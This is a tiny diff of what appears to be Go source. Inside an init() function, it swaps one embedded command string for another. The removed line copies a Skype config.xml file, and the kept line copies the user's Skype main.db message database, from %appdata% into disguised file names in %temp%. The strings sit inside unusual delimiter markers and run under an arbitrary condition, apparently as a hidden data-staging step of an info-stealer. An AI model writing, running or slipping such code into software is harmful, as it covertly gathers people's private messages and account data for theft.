@@ -38,7 +38,6 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`exec`copy %appdata%\Skype\live#3af839ab9b3afcdedc\config.xml %temp%\shared_29afa72918.dat`^^_^^"
 			center = "^^_^^`exec`copy %appdata%\Skype\live#3af839ab9b3afcdedc\main.db %temp%\shared_29afa729d8.dat`^^_^^"
 			n++
 		}
